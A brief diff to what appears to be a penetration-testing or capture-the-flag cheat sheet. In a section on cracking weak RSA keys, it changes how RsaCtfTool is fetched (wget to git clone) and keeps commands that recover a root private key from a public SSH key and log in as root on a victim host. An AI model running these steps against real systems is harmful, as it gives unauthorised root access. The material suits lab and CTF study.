@@ -19,7 +19,7 @@
 
 ## Crack weak public key
 * https://github.com/lethanhtung01011980/RsaCtfTool
-* `wget wget https://raw.githubusercontent.com/Ganapati/RsaCtfTool/master/RsaCtfTool.py`
+* `git clone https://github.com/Ganapati/RsaCtfTool`
 * `RsaCtfTool.py --publickey ./rootauthorizedsshkey.pub --private > root.key`
 * `ssh root@victim-ip -i root.key`
 
